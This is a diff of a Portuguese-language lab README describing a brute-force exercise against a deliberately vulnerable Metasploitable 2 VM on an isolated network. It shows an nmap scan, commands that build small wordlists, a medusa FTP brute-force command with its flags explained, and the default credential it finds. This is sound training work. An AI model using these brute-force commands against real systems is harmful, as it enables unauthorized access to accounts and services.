@@ -17,32 +17,48 @@ O ambiente foi virtualizado no **Oracle VM VirtualBox** utilizando uma rede isol
 | **Alvo** | Metasploitable 2 | Servidor vulnerável (FTP, Web/DVWA, SMB) | `192.168.10.18` |
 
 ###  Reconhecimento Inicial (Nmap)
-Antes de iniciar os testes de credenciais, foi realizada uma varredura de portas e serviços ativos no alvo:
+Antes de iniciar os testes de credenciais, foi realizada uma varredura de portas e serviços ativos no alvo: 
 
 ```bash
+Comando utilizado:
 nmap -sV -p 21,80,139,445 192.168.10.18
 
+Resultados:
 Porta 21/tcp: vsftpd 2.3.4 (FTP)
 
 Porta 80/tcp: Apache httpd (Hospedando o DVWA)
 
 Portas 139/445/tcp: Samba smbd (SMB)
+```
 
-**Criação das Wordlists**
+# Criação das Wordlists
+
 Para otimizar o tempo de execução no laboratório, foram criadas listas personalizadas na pasta /wordlists:
+```bash
+usuarios.txt
+```
+Contém usuários padrão e comuns (msfadmin, admin, user, root, service).
 
-usuarios.txt: Contém usuários padrão e comuns (msfadmin, admin, user, root, service).
-comando: echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
-
-senhas.txt: Contém senhas fracas e padrões (msfadmin, admin, 123456, password, toor).
+Comando: 
+```bash
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+```
+```bash
+senhas.txt
+```
+Contém senhas fracas e padrões (msfadmin, admin, 123456, password, toor)
+```bash
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
-
-**Cenários de Ataque Executados**
-1. Força Bruta no Serviço FTP
+```
+# Cenários de Ataque Executados
+Força Bruta no Serviço FTP
 O protocolo FTP transmite dados em texto claro e, quando mal configurado, permite múltiplas tentativas consecutivas de autenticação sem bloqueio.
 
 Comando utilizado:
+```bash
 medusa -h 192.168.10.18 -U users.txt -P pass.txt -M ftp -t 4
+```
+
 -h: IP do host alvo.
 
 -U -P: Caminhos para as wordlists de usuários e senhas.
@@ -50,6 +66,12 @@ medusa -h 192.168.10.18 -U users.txt -P pass.txt -M ftp -t 4
 -M ftp: Módulo correspondente ao serviço alvo.
 
 -t 4: Define 4 threads simultâneas para agilizar o teste
-Validação:
-Após identificar a credencial válida (msfadmin:msfadmin), o acesso foi validado conectando-se diretamente via cliente FTP:
-comando: ftp 192.168.10.18
+
+# Validação:
+
+Após identificar a credencial válida **(msfadmin:msfadmin)**, o acesso foi validado conectando-se diretamente via cliente FTP:
+comando: 
+```bash
+ftp 192.168.10.18
+
+```
